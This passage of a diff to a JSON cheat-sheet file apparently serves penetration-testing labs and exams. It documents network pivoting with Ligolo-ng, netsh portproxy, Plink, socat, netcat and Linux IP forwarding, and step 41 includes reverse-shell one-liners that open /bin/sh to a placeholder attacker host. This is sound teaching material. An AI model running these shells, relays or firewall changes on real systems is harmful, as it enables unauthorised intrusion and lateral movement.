+        "lookFor": "a new session in the proxy console and the `agent` process on Windows.",
+        "decision": "no SSH and no Linux binary → the Windows agent with a TUN on Kali is the cleanest full-subnet route.",
+        "next": "Step 26.",
+        "mistake": "running the `proxy` binary on Windows — the agent is the Windows side.",
+        "evidence": "the session entry and the process listing."
+       },
+       "notes": "",
+       "tables": [],
+       "service": "pivoting",
+       "tags": [
+        "pivoting"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "tunneling-30",
+       "n": "26",
+       "title": "Create and activate the TUN interface",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "# in the Ligolo-ng proxy console, with a session selected\ninterface_create --name <INTERFACE>\ntunnel_start --tun <INTERFACE>\n# on Kali, in a normal shell\nip -br addr show <INTERFACE>\n# cleanup in the console: tunnel_stop, then ifdel --name <INTERFACE>"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "purpose": "Create the Ligolo-ng interface and start packet forwarding through the selected agent.",
+        "prereqs": "the proxy needs `CAP_NET_ADMIN` or root on Kali to create a TUN. Not executed for this note.",
+        "lookFor": "`interface_create` reporting the interface and `tunnel_start` starting forwarding.",
+        "decision": "permission denied → run the proxy with `sudo`; an existing interface → run `tunnel_stop` and `ifdel --name <INTERFACE>` first.",
+        "next": "Step 27.",
+        "mistake": "adding a route before the TUN exists — the route would point at no interface.",
+        "evidence": "the interface creation and tunnel-start lines plus the interface listing."
+       },
+       "notes": "",
+       "tables": [],
+       "service": "pivoting",
+       "tags": [
+        "pivoting"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "tunneling-31",
+       "n": "27",
+       "title": "Add internal subnet routes",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "# in the Ligolo-ng console: add the network behind the active agent\nroute_add --name <INTERFACE> --route <INTERNAL_SUBNET>\n# verify from a Kali shell\nip route get <INTERNAL_IP>\n# cleanup in the console\nroute_del --route <INTERNAL_SUBNET>"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "purpose": "Route the internal network through the Ligolo-ng TUN so tools run without proxychains.",
+        "prereqs": "Access to the stated execution context and the tool shown in the command block; no extra privilege is required for the listed flags.",
+        "lookFor": "`ip route get <INTERNAL_IP>` choosing `<INTERFACE>`.",
+        "decision": "use `route_add` **or** a manual `sudo ip route add <INTERNAL_SUBNET> dev <INTERFACE>`, not both; the console command registers and manages the route for you.",
+        "next": "Step 29.",
+        "mistake": "adding a manual kernel route after `route_add` and getting a duplicate-route error.",
+        "evidence": "the route output showing the internal subnet via the TUN."
+       },
+       "notes": "",
+       "tables": [],
+       "service": "pivoting",
+       "tags": [
+        "pivoting"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "tunneling-32",
+       "n": "28",
+       "title": "Multiple internal subnets through one agent",
+       "priority": "Advanced",
+       "priorityRaw": "Advanced",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "# in the console, one route per network behind the pivot\nroute_add --name <INTERFACE> --route <INTERNAL_SUBNET>\n# repeat with each additional CIDR, then verify from a Kali shell\nip route\n# cleanup in the console\nroute_del --route <INTERNAL_SUBNET>"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "purpose": "Add one Ligolo-ng route per internal CIDR behind the same pivot.",
+        "prereqs": "Access to the stated execution context and the tool shown in the command block; no extra privilege is required for the listed flags.",
+        "lookFor": "each internal CIDR appearing in `ip route` with the TUN as the egress device.",
+        "decision": "overlapping CIDRs → use the more specific one and remove the broader route.",
+        "next": "enumerate each subnet.",
+        "mistake": "assuming the agent learns all networks automatically — it does not.",
+        "evidence": "the full routing table."
+       },
+       "notes": "",
+       "tables": [],
+       "service": "pivoting",
+       "tags": [
+        "pivoting"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "tunneling-33",
+       "n": "29",
+       "title": "Start a Ligolo-ng listener for one port",
+       "priority": "Conditional",
+       "priorityRaw": "Conditional",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "# in the Ligolo-ng console\nlistener_add --addr 0.0.0.0:<REMOTE_PORT> --to <INTERNAL_IP>:<TARGET_PORT> --tcp\nlistener_list\n# verify from a Kali shell\ncurl -v http://127.0.0.1:<REMOTE_PORT>/\n# cleanup in the console\nlistener_stop 1"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "purpose": "Relay a single TCP port through Ligolo-ng without routing a whole subnet.",
+        "prereqs": "the exact `listener_add` syntax changed between Ligolo-ng releases; check `help listener_add` in your console. This was not run for this note. **Initiator:** the proxy listens on **Kali**; the agent carries the connection to `<INTERNAL_IP>`.",
+        "lookFor": "the listener in `listener_list` and a service response.",
+        "decision": "one port without a TUN → listener; whole subnet → Steps 26-27.",
+        "next": "connect directly to the local port.",
+        "mistake": "using a listener for a host that the TUN route already covers — unnecessary indirection.",
+        "evidence": "the listener listing and the response."
+       },
+       "notes": "",
+       "tables": [],
+       "service": "pivoting",
+       "tags": [
+        "pivoting"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "tunneling-34",
+       "n": "30",
+       "title": "Verify and clean up Ligolo-ng routing",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "ip -br addr show <INTERFACE>\nip route get <INTERNAL_IP>\nnmap -Pn -sT -p <TARGET_PORT> <INTERNAL_IP>\nnxc smb <INTERNAL_IP> -u <USERNAME> -p <PASSWORD>\n# cleanup in the Ligolo-ng console: route_del --route <INTERNAL_SUBNET>; tunnel_stop; ifdel --name <INTERFACE>"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "purpose": "Confirm Ligolo-ng reachability with direct tools and remove the TUN route afterwards.",
+        "prereqs": "Access to the stated execution context and the tool shown in the command block; no extra privilege is required for the listed flags.",
+        "lookFor": "a route via the TUN, an open port, and a valid SMB response with no proxychains prefix on either command.",
+        "decision": "nmap works but a tool fails → that tool is not using the system route; try SOCKS instead.",
+        "next": "remove routes before the next lab machine.",
+        "mistake": "leaving the TUN route behind — later traffic silently goes through a dead pivot.",
+        "evidence": "the route check and the enumeration output."
+       },
+       "notes": "",
+       "tables": [],
+       "service": "pivoting",
+       "tags": [
+        "pivoting"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "tunneling-windows-native-pivoting",
+     "title": "Windows Native Pivoting",
+     "rawTitle": "6. Windows Native Pivoting",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "tunneling-08",
+       "n": "31",
+       "title": "netsh interface portproxy",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "windows",
+       "status": "Syntax Checked",
+       "statusRaw": "Syntax Checked",
+       "commands": [
+        {
+         "lang": "cmd",
+         "code": "netsh interface portproxy add v4tov4 listenport=<LOCAL_PORT> listenaddress=0.0.0.0 connectport=<TARGET_PORT> connectaddress=<INTERNAL_IP>\nnetsh interface portproxy show all\nnetsh advfirewall firewall add rule name=\"pivot-<LOCAL_PORT>\" dir=in action=allow protocol=TCP localport=<LOCAL_PORT>\nnetsh interface portproxy delete v4tov4 listenport=<LOCAL_PORT> listenaddress=0.0.0.0\nnetsh advfirewall firewall delete rule name=\"pivot-<LOCAL_PORT>\""
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "purpose": "Forward one internal Windows-reachable TCP port with the built-in netsh portproxy.",
+        "prereqs": "an elevated command prompt (local administrator) and the IPv6 compatibility layer enabled on some systems. No rule was added to a live host for this note. **Initiator:** Kali connects to `<PIVOT_IP>:<LOCAL_PORT>`; the listener is on the **Windows pivot**.",
+        "lookFor": "the rule in `show all` and a service response from Kali.",
+        "decision": "admin on a Windows host that reaches the internal subnet → no binaries needed.",
+        "next": "connect to `<PIVOT_IP>:<LOCAL_PORT>`.",
+        "mistake": "adding the portproxy but not the firewall rule, then concluding it does not work.",
+        "evidence": "`show all` output and the successful connection."
+       },
+       "notes": "",
+       "tables": [],
+       "service": "pivoting",
+       "tags": [
+        "pivoting"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "tunneling-35",
+       "n": "32",
+       "title": "View and remove portproxy rules",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "windows",
+       "status": "Syntax Checked",
+       "statusRaw": "Syntax Checked",
+       "commands": [
+        {
+         "lang": "cmd",
+         "code": "netsh interface portproxy show all\nnetsh interface portproxy show v4tov4\nnetsh interface portproxy delete v4tov4 listenport=<LOCAL_PORT> listenaddress=0.0.0.0\nnetsh advfirewall firewall show rule name=\"pivot-<LOCAL_PORT>\""
+        },
+        {
+         "lang": "powershell",
+         "code": "Get-NetFirewallRule -DisplayName \"pivot-<LOCAL_PORT>\" | Select-Object Name, Enabled, Direction"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "purpose": "Inspect portproxy rules before changing them and delete the exact listener you added.",
+        "prereqs": "Access to the stated execution context and the tool shown in the command block; no extra privilege is required for the listed flags.",
+        "lookFor": "the exact listen address/port before deleting — a wildcard rule can affect other services.",
+        "decision": "stale rule from a previous machine → delete it before testing a new one.",
+        "next": "re-add with the correct internal address.",
+        "mistake": "deleting by port only while several listen addresses exist.",
+        "evidence": "the before/after `show all` output."
+       },
+       "notes": "",
+       "tables": [],
+       "service": "pivoting",
+       "tags": [
+        "pivoting"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "tunneling-36",
+       "n": "33",
+       "title": "Windows firewall rule for the forwarded port",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "windows",
+       "status": "Syntax Checked",
+       "statusRaw": "Syntax Checked",
+       "commands": [
+        {
+         "lang": "cmd",
+         "code": "netsh advfirewall firewall add rule name=\"pivot-<LOCAL_PORT>\" dir=in action=allow protocol=TCP localport=<LOCAL_PORT> remoteip=<ATTACKER_IP>\nnetsh advfirewall firewall show rule name=\"pivot-<LOCAL_PORT>\"\nnetsh advfirewall firewall delete rule name=\"pivot-<LOCAL_PORT>\""
+        },
+        {
+         "lang": "powershell",
+         "code": "Test-NetConnection -ComputerName <PIVOT_IP> -Port <LOCAL_PORT>"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "purpose": "Allow Kali to reach the portproxy listener with a scoped Windows firewall rule.",
+        "prereqs": "elevated shell; the rule name must be unique on the host.",
+        "lookFor": "the rule listed as enabled and a successful TCP test from Kali.",
+        "decision": "restrict `remoteip` to `<ATTACKER_IP>` where possible to avoid exposing the forward to the whole network.",
+        "next": "test the forwarded service.",
+        "mistake": "allowing all remote addresses on a shared lab subnet.",
+        "evidence": "the rule listing and the successful connection."
+       },
+       "notes": "",
+       "tables": [],
+       "service": "pivoting",
+       "tags": [
+        "pivoting"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "tunneling-37",
+       "n": "34",
+       "title": "Enable and inspect Windows IP forwarding",
+       "priority": "Conditional",
+       "priorityRaw": "Conditional",
+       "runOn": "windows",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "powershell",
+         "code": "(Get-ItemProperty -Path 'HKLM:\\SYSTEM\\CurrentControlSet\\Services\\Tcpip\\Parameters' -Name IPEnableRouter).IPEnableRouter\nSet-ItemProperty -Path 'HKLM:\\SYSTEM\\CurrentControlSet\\Services\\Tcpip\\Parameters' -Name IPEnableRouter -Value 1\nRemove-ItemProperty -Path 'HKLM:\\SYSTEM\\CurrentControlSet\\Services\\Tcpip\\Parameters' -Name IPEnableRouter -ErrorAction SilentlyContinue"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "purpose": "Check or enable IPEnableRouter when the Windows pivot must route rather than portproxy.",
+        "prereqs": "local administrator; the change takes effect after a reboot. No host was modified for this note.",
+        "lookFor": "the value changing from 0 to 1 and routing working after reboot.",
+        "decision": "portproxy only needs a local listener; full subnet routing needs `IPEnableRouter` plus a routing service.",
+        "next": "prefer Ligolo-ng or a Linux pivot for full-subnet work.",
+        "mistake": "expecting the registry change to take effect immediately.",
+        "evidence": "the before/after registry value."
+       },
+       "notes": "",
+       "tables": [],
+       "service": "pivoting",
+       "tags": [
+        "pivoting"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "tunneling-38",
+       "n": "35",
+       "title": "PowerShell network discovery on a Windows pivot",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "windows",
+       "status": "Syntax Checked",
+       "statusRaw": "Syntax Checked",
+       "commands": [
+        {
+         "lang": "powershell",
+         "code": "Get-NetIPConfiguration | Select-Object InterfaceAlias, IPv4Address, IPv4DefaultGateway\nGet-NetRoute | Select-Object DestinationPrefix, NextHop, InterfaceIndex\nGet-NetNeighbor | Select-Object IPAddress, LinkLayerAddress, State\nGet-NetTCPConnection -State Listen | Select-Object LocalAddress, LocalPort, OwningProcess"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "purpose": "Use native PowerShell cmdlets to find interfaces, routes, neighbours and listeners.",
+        "prereqs": "Access to the stated execution context and the tool shown in the command block; no extra privilege is required for the listed flags.",
+        "lookFor": "an internal-facing interface and neighbours in the internal range.",
+        "decision": "use these instead of installing scanning tools on the pivot when you only need reachability facts.",
+        "next": "feed the discovered CIDR into `<INTERNAL_SUBNET>`.",
+        "mistake": "running these from Kali — they describe the Windows host only.",
+        "evidence": "the interface and route output from the pivot."
+       },
+       "notes": "",
+       "tables": [],
+       "service": "pivoting",
+       "tags": [
+        "pivoting"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "tunneling-39",
+       "n": "36",
+       "title": "Plink reverse forward from Windows",
+       "priority": "Conditional",
+       "priorityRaw": "Conditional",
+       "runOn": "windows",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "cmd",
+         "code": "plink.exe -ssh -N -R <REMOTE_PORT>:<INTERNAL_IP>:<TARGET_PORT> <USERNAME>@<ATTACKER_IP> -pw <PASSWORD>\nnetstat -ano | findstr <REMOTE_PORT>"
+        },
+        {
+         "lang": "powershell",
+         "code": "ssh -N -R <REMOTE_PORT>:<INTERNAL_IP>:<TARGET_PORT> <USERNAME>@<ATTACKER_IP>\nGet-NetTCPConnection -LocalPort <REMOTE_PORT> -ErrorAction SilentlyContinue"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "purpose": "Create a reverse SSH forward from Windows when inbound access to the pivot is blocked.",
+        "prereqs": "`plink.exe` on the pivot and an SSH server on Kali with `GatewayPorts clientspecified` if others must use the listener. Not executed for this note. **Initiator:** the Windows pivot connects outward; the listener appears on **Kali**.",
+        "lookFor": "a response from `127.0.0.1:<REMOTE_PORT>` on Kali.",
+        "decision": "inbound to the pivot is blocked → reverse Plink is the native Windows answer.",
+        "next": "enumerate the service from Kali.",
+        "mistake": "forgetting to start `sshd` on Kali.",
+        "evidence": "the Plink command and the Kali-side response."
+       },
+       "notes": "",
+       "tables": [],
+       "service": "pivoting",
+       "tags": [
+        "pivoting"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "tunneling-40",
+       "n": "37",
+       "title": "Windows routing table inspection and cleanup",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "windows",
+       "status": "Syntax Checked",
+       "statusRaw": "Syntax Checked",
+       "commands": [
+        {
+         "lang": "cmd",
+         "code": "route print\nroute print <INTERNAL_IP>"
+        },
+        {
+         "lang": "powershell",
+         "code": "Get-NetRoute -DestinationPrefix <INTERNAL_SUBNET> | Remove-NetRoute -Confirm:$false"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "purpose": "Inspect Windows routes and remove the internal route during rollback.",
+        "prereqs": "Access to the stated execution context and the tool shown in the command block; no extra privilege is required for the listed flags.",
+        "lookFor": "the persistent route entry you added, with the correct mask and interface.",
+        "decision": "a static route to the internal subnet is only needed when the pivot is also a router; remove it during cleanup.",
+        "next": "verify with `route print` after deletion.",
+        "mistake": "adding a /32 route when the whole internal subnet is behind the next hop.",
+        "evidence": "the before/after routing table."
+       },
+       "notes": "",
+       "tables": [],
+       "service": "pivoting",
+       "tags": [
+        "pivoting"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "tunneling-socat-and-netcat",
+     "title": "Socat and Netcat",
+     "rawTitle": "7. Socat and Netcat",
      "blocks": [
       {
        "type": "step",
        "id": "tunneling-07",
-       "n": "07",
-       "title": "socat relay",
-       "priority": "Conditional",
-       "priorityRaw": "Conditional",
-       "runOn": "pivot",
+       "n": "38",
+       "title": "Socat TCP port forward",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "either",
        "status": "Syntax Checked",
        "statusRaw": "Syntax Checked",
        "commands": [
         {
          "lang": "bash",
-         "code": "socat TCP-LISTEN:<LOCAL_PORT>,fork TCP:<TARGET_IP>:<REMOTE_PORT>\n# bind to all interfaces so other hosts can use it\nsocat TCP-LISTEN:<LOCAL_PORT>,fork,bind=0.0.0.0 TCP:<TARGET_IP>:<REMOTE_PORT>"
+         "code": "socat TCP-LISTEN:<LOCAL_PORT>,fork TCP:<INTERNAL_IP>:<TARGET_PORT>\n# bind to a specific address instead of all interfaces\nsocat TCP-LISTEN:<LOCAL_PORT>,fork,bind=<PIVOT_IP> TCP:<INTERNAL_IP>:<TARGET_PORT>\n# verify from Kali\ncurl -v http://<PIVOT_IP>:<LOCAL_PORT>/\n# cleanup: Ctrl-C, or kill the PID shown by ss\nfuser -k <LOCAL_PORT>/tcp"
         }
        ],
        "outputs": [],
        "fields": {
-        "lookFor": "connections to `<LOCAL_PORT>` being relayed to `<TARGET_IP>:<REMOTE_PORT>`.",
-        "decision": "need many ports → SOCKS. Need one port and no SSH/chisel → socat.",
+        "purpose": "Relay one TCP port to an internal service with socat when no SSH is available.",
+        "prereqs": "Access to the stated execution context and the tool shown in the command block; no extra privilege is required for the listed flags. **Initiator:** the relay listens wherever you run it; if run on the pivot, Kali connects to `<PIVOT_IP>:<LOCAL_PORT>`.",
+        "lookFor": "a connection being relayed to `<INTERNAL_IP>:<TARGET_PORT>`.",
+        "decision": "one port and no SSH/chisel → socat. Many ports → SOCKS.",
         "next": "connect to the relay.",
         "mistake": "omitting `fork` — socat then handles exactly one connection and exits.",
         "evidence": "a successful connection through the relay."
@@ -13700,27 +15368,29 @@
       },
       {
        "type": "step",
-       "id": "tunneling-08",
-       "n": "08",
-       "title": "Windows portproxy",
+       "id": "tunneling-41",
+       "n": "39",
+       "title": "Socat reverse relay to Kali",
        "priority": "Conditional",
        "priorityRaw": "Conditional",
-       "runOn": "pivot",
-       "status": "Syntax Checked",
-       "statusRaw": "Syntax Checked",
+       "runOn": "either",
+       "status": "Documented",
+       "statusRaw": "Documented",
        "commands": [
         {
-         "lang": "cmd",
-         "code": "netsh interface portproxy add v4tov4 listenport=<LOCAL_PORT> listenaddress=0.0.0.0 connectport=<REMOTE_PORT> connectaddress=<TARGET_IP>\nnetsh interface portproxy show all\nnetsh advfirewall firewall add rule name=\"portproxy\" dir=in action=allow protocol=TCP localport=<LOCAL_PORT>"
+         "lang": "bash",
+         "code": "# on Kali: bridge a user-facing port and the port the pivot will dial\nsocat TCP-LISTEN:<LOCAL_PORT>,fork TCP-LISTEN:<REMOTE_PORT>,fork\n# on the pivot: connect out to Kali and join that channel to the internal service\nsocat TCP:<ATTACKER_IP>:<REMOTE_PORT> TCP:<INTERNAL_IP>:<TARGET_PORT>\n# verify on Kali\ncurl -v http://127.0.0.1:<LOCAL_PORT>/\n# cleanup on both sides\nfuser -k <LOCAL_PORT>/tcp\nfuser -k <REMOTE_PORT>/tcp"
         }
        ],
        "outputs": [],
        "fields": {
-        "lookFor": "the rule listed by `show all`, and the port reachable from Kali.",
-        "decision": "you have admin on a Windows host that reaches the internal subnet → portproxy, no binaries needed.",
-        "next": "connect to `<PIVOT_IP>:<LOCAL_PORT>`.",
-        "mistake": "adding the portproxy but not the firewall rule, then concluding it does not work. Both are required.",
-        "evidence": "`show all` output and a successful connection."
+        "purpose": "Bridge a Kali listener to an internal service when only outbound traffic from the pivot is allowed.",
+        "prereqs": "the pivot must be allowed to connect out to Kali. Not executed for this note. **Initiator:** the pivot dials Kali; the user-facing listener is on **Kali** `<LOCAL_PORT>`.",
+        "lookFor": "a service response on Kali's `<LOCAL_PORT>`.",
+        "decision": "inbound to the pivot blocked → reverse socat; the two listeners on Kali are bridged by socat itself.",
+        "next": "enumerate through the local port.",
+        "mistake": "pointing the Kali-side socat at `<INTERNAL_IP>`, which Kali cannot reach.",
+        "evidence": "both socat sessions and the response."
        },
        "notes": "",
        "tables": [],
@@ -13731,27 +15401,165 @@
       },
       {
        "type": "step",
-       "id": "tunneling-09",
-       "n": "09",
-       "title": "sshuttle",
+       "id": "tunneling-42",
+       "n": "40",
+       "title": "Netcat listener and connectivity check",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "either",
+       "status": "Syntax Checked",
+       "statusRaw": "Syntax Checked",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "nc -lvnp <LOCAL_PORT>\nnc -vz <INTERNAL_IP> <TARGET_PORT>"
+        },
+        {
+         "lang": "bash",
+         "code": "ncat --listen --verbose <LOCAL_PORT>\nncat -z -v <INTERNAL_IP> <TARGET_PORT>"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "purpose": "Use Netcat to prove reachability from the pivot before building a tunnel.",
+        "prereqs": "Access to the stated execution context and the tool shown in the command block; no extra privilege is required for the listed flags. **Initiator:** the listener runs wherever you start it; the connectivity check runs on the host that must reach the target.",
+        "lookFor": "`succeeded!` / `open` for the target port.",
+        "decision": "use `nc -vz` from the **pivot** first — that proves reachability before building a tunnel.",
+        "next": "choose the tunnel that fits the port count.",
+        "mistake": "OpenBSD `nc` has no `-e`; traditional `nc` and Ncat differ in listener flags. Check `nc -h` / `ncat -h`.",
+        "evidence": "the successful port check from the pivot."
+       },
+       "notes": "",
+       "tables": [],
+       "service": "pivoting",
+       "tags": [
+        "pivoting"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "tunneling-43",
+       "n": "41",
+       "title": "Reverse connection with Netcat implementations",
        "priority": "Conditional",
        "priorityRaw": "Conditional",
-       "runOn": "kali",
+       "runOn": "pivot",
        "status": "Documented",
        "statusRaw": "Documented",
        "commands": [
         {
          "lang": "bash",
-         "code": "sshuttle -r <USERNAME>@<TARGET_IP> <TARGET_IP>/24\n# typical: route the internal subnet\nsshuttle -r <USERNAME>@<TARGET_IP> 10.10.10.0/24"
+         "code": "# on Kali (listener)\nnc -lvnp <LOCAL_PORT>\n# on the pivot — traditional netcat only\nnc -e /bin/sh <ATTACKER_IP> <LOCAL_PORT>\n# on the pivot — Ncat equivalent\nncat --exec /bin/sh <ATTACKER_IP> <LOCAL_PORT>\n# verify on Kali: an interactive shell\n# cleanup: close the shell, then fuser -k <LOCAL_PORT>/tcp"
         }
        ],
        "outputs": [],
        "fields": {
-        "lookFor": "`c: Connected to server` and direct tool usage with **no** proxychains prefix.",
-        "decision": "you have SSH and root on Kali, and want transparent routing for every tool → sshuttle. No root or no SSH → SOCKS.",
-        "next": "run tools normally against the routed subnet.",
-        "mistake": "passing the pivot's own `/24` instead of the **internal** subnet you need. Also: sshuttle needs Python on the pivot.",
-        "evidence": "a successful direct connection to an internal host."
+        "purpose": "Choose the correct Netcat implementation for an outbound reverse shell.",
+        "prereqs": "traditional `netcat-traditional` or Ncat is required; OpenBSD `nc` does not support `-e`. No reverse shell was executed for this note. **Initiator:** the pivot connects outward; the listener is on **Kali**.",
+        "lookFor": "an interactive shell on the Kali listener.",
+        "decision": "use this for access, not for pivoting — follow it with a proper tunnel for enumeration.",
+        "next": "Step 38 or Step 15 for a reusable relay.",
+        "mistake": "assuming `-e` exists everywhere; OpenBSD `nc` silently rejects it.",
+        "evidence": "the shell session with the pivot's hostname."
+       },
+       "notes": "",
+       "tables": [],
+       "service": "pivoting",
+       "tags": [
+        "pivoting"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "tunneling-44",
+       "n": "42",
+       "title": "Netcat port relay",
+       "priority": "Advanced",
+       "priorityRaw": "Advanced",
+       "runOn": "pivot",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "mkfifo /tmp/pivotfifo\ncat /tmp/pivotfifo | nc <INTERNAL_IP> <TARGET_PORT> | nc -l -p <LOCAL_PORT> > /tmp/pivotfifo\n# verify from Kali\nnc -vz <PIVOT_IP> <LOCAL_PORT>\n# cleanup\nrm -f /tmp/pivotfifo\nfuser -k <LOCAL_PORT>/tcp"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "purpose": "Relay a port with a FIFO when no dedicated relay binary exists.",
+        "prereqs": "traditional netcat with `-p` on listen; Ncat uses `--listen` and a different relay pattern. Check your build with `nc -h`. Not executed for this note. **Initiator:** the pivot listens; Kali connects to `<PIVOT_IP>:<LOCAL_PORT>`.",
+        "lookFor": "a successful TCP connection and relayed service banner.",
+        "decision": "socat is cleaner when available — use this only when no relay binary exists.",
+        "next": "enumerate the service.",
+        "mistake": "trying this with OpenBSD `nc`, where `-l -p` is not valid.",
+        "evidence": "the relayed banner."
+       },
+       "notes": "",
+       "tables": [],
+       "service": "pivoting",
+       "tags": [
+        "pivoting"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "tunneling-45",
+       "n": "43",
+       "title": "Background listeners with Ncat",
+       "priority": "Conditional",
+       "priorityRaw": "Conditional",
+       "runOn": "either",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "ncat --listen --keep-open <LOCAL_PORT> &\nss -tlnp | grep <LOCAL_PORT>\nkill 12345"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "purpose": "Keep an Ncat listener alive across multiple callbacks with --keep-open.",
+        "prereqs": "Access to the stated execution context and the tool shown in the command block; no extra privilege is required for the listed flags.",
+        "lookFor": "the listener surviving the shell and accepting more than one connection.",
+        "decision": "`--keep-open` matters for repeated callbacks; plain `nc -l` exits after the first connection.",
+        "next": "collect your callbacks.",
+        "mistake": "backgrounding without redirecting output and losing the process with the terminal.",
+        "evidence": "the listening socket."
+       },
+       "notes": "",
+       "tables": [],
+       "service": "pivoting",
+       "tags": [
+        "pivoting"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "tunneling-46",
+       "n": "44",
+       "title": "Verify and clean up relays",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "either",
+       "status": "Syntax Checked",
+       "statusRaw": "Syntax Checked",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "ss -tlnp | grep -E '<LOCAL_PORT>|<REMOTE_PORT>'\nnc -vz 127.0.0.1 <LOCAL_PORT>\ncurl -v http://127.0.0.1:<LOCAL_PORT>/\nfuser -k <LOCAL_PORT>/tcp"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "purpose": "Confirm a relay returns real service data and remove the listener and FIFO.",
+        "prereqs": "Access to the stated execution context and the tool shown in the command block; no extra privilege is required for the listed flags.",
+        "lookFor": "a listening socket and a real service response.",
+        "decision": "the port is open but no banner → the relay's target is wrong or the target service is down.",
+        "next": "test the target directly from the pivot.",
+        "mistake": "leaving a fifo or listener behind on a shared machine.",
+        "evidence": "the socket listing and the service response."
        },
        "notes": "",
        "tables": [],
@@ -13764,33 +15572,35 @@
      "tables": []
     },
     {
-     "id": "tunneling-chains-and-verification",
-     "title": "Chains and verification",
-     "rawTitle": "D. Chains and verification",
+     "id": "tunneling-linux-network-forwarding",
+     "title": "Linux Network Forwarding",
+     "rawTitle": "8. Linux Network Forwarding",
      "blocks": [
       {
        "type": "step",
-       "id": "tunneling-10",
-       "n": "10",
-       "title": "Double pivot",
-       "priority": "Advanced",
-       "priorityRaw": "Advanced",
-       "runOn": "kali",
-       "status": "Documented",
-       "statusRaw": "Documented",
+       "id": "tunneling-47",
+       "n": "45",
+       "title": "Enable IPv4 forwarding",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "pivot",
+       "status": "Syntax Checked",
+       "statusRaw": "Syntax Checked",
        "commands": [
         {
          "lang": "bash",
-         "code": "# SSH jump host, then SOCKS that exits at the second pivot\nssh -D 1080 -J <USERNAME>@<PIVOT1_IP> <USERNAME>@<PIVOT2_IP>\n# or chain a second chisel hop through the first SOCKS"
+         "code": "sudo sysctl net.ipv4.ip_forward\nsudo sysctl -w net.ipv4.ip_forward=1\nsudo sysctl -w net.ipv4.ip_forward=0"
         }
        ],
        "outputs": [],
        "fields": {
-        "lookFor": "`127.0.0.1:1080` now exiting inside the second network.",
-        "decision": "each additional hop adds latency and failure points — only add one when the target is genuinely unreachable from the first pivot.",
-        "next": "re-run Step 04 against the new exit.",
-        "mistake": "stacking proxychains on proxychains. One SOCKS entry that already exits deep enough is cleaner than two.",
-        "evidence": "the hop chain and a request that only succeeds through it."
+        "purpose": "Enable kernel IP forwarding on the Linux pivot before adding FORWARD or NAT rules.",
+        "prereqs": "root on the Linux pivot. The change is runtime-only; restore it during cleanup. It was not applied to a live host for this note.",
+        "lookFor": "the value changing from 0 to 1.",
+        "decision": "a single DNAT rule still needs forwarding — do not skip this because the tunnel is \"only one port\".",
+        "next": "Step 46.",
+        "mistake": "relying on `/etc/sysctl.conf` persisting across exam resets.",
+        "evidence": "the before/after `sysctl` output."
        },
        "notes": "",
        "tables": [],
@@ -13801,9 +15611,421 @@
       },
       {
        "type": "step",
-       "id": "tunneling-11",
-       "n": "11",
-       "title": "Prove the tunnel works",
